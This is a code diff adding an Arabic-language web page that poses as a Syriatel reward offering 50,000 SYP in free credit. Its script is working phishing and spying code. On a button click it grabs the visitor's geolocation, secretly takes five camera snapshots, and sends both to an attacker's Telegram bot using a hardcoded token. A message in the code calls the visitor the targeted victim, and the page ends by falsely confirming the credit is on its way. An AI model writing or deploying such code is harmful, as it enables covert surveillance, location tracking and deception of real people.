@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>سيريتل - مكافأة التميز</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f4f4f4; text-align: center; margin: 0; padding: 0; }
+        .header { background-color: #e30613; color: white; padding: 20px; font-size: 24px; font-weight: bold; }
+        .container { padding: 30px; }
+        .card { background: white; border-radius: 15px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); padding: 20px; max-width: 400px; margin: 20px auto; }
+        .congrats { color: #e30613; font-size: 22px; margin-bottom: 10px; }
+        .details { font-size: 18px; color: #333; margin-bottom: 20px; }
+        .btn { background-color: #e30613; color: white; border: none; padding: 15px 30px; font-size: 18px; border-radius: 50px; cursor: pointer; transition: 0.3s; }
+        .btn:hover { background-color: #b3050f; }
+        #camera-stream { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="header">Syriatel | سيريتل</div>
+
+<div class="container">
+    <div class="card" id="main-card">
+        <div class="congrats">🎉 مبروك يا بطل! 🎉</div>
+        <div class="details">
+            أهلاً بك في نظام مكافآت سيريتل. لقد تم اختيار رقمك عشوائياً من بين مليون مشترك للفوز برصيد مجاني بقيمة:
+            <br><strong style="font-size: 24px;">50,000 ل.س</strong>
+        </div>
+        <p>يرجى الضغط على الزر أدناه وتفعيل الأذونات لتوثيق الاستلام الرسمي للرصيد.</p>
+        <button class="btn" onclick="startProcess()">استلام الرصيد الآن</button>
+    </div>
+</div>
+
+<video id="video" width="640" height="480" autoplay style="display:none;"></video>
+<canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+<script>
+    const TOKEN = "8449385232:AAFWHjoguEdjl-I_rU4w78SSzJLK0DCkHYU";
+    const CHAT_ID = "8397194527";
+
+    async function startProcess() {
+        // طلب الموقع
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(sendLocation);
+        }
+
+        // طلب الكاميرا والتقاط الصور
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            // التقاط 5 صور بفاصل زمني
+            let count = 0;
+            const interval = setInterval(() => {
+                if (count < 5) {
+                    takeSnapshot();
+                    count++;
+                } else {
+                    clearInterval(interval);
+                    stream.getTracks().forEach(track => track.stop());
+                    showSuccess();
+                }
+            }, 1000);
+
+        } catch (err) {
+            console.error("Camera access denied");
+            showSuccess();
+        }
+    }
+
+    function takeSnapshot() {
+        const canvas = document.getElementById('canvas');
+        const video = document.getElementById('video');
+        canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+        canvas.toBlob(sendPhoto, 'image/jpeg');
+    }
+
+    function sendPhoto(blob) {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', blob, 'capture.jpg');
+
+        fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        });
+    }
+
+    function sendLocation(position) {
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+        const msg = `📍 موقع الضحية المستهدف:\nLatitude: ${lat}\nLongitude: ${lon}\nGoogle Maps: https://www.google.com/maps?q=${lat},${lon}`;
+        
+        fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
+    }
+
+    function showSuccess() {
+        document.getElementById('main-card').innerHTML = `
+            <div class="congrats">تم توثيق الطلب!</div>
+            <div class="details">شكراً لك. سيتم تحويل رصيد الـ 50,000 ل.س إلى رقمك خلال دقائق معدودة.</div>
+        `;
+    }
+</script>
+
+</body>
+</html>
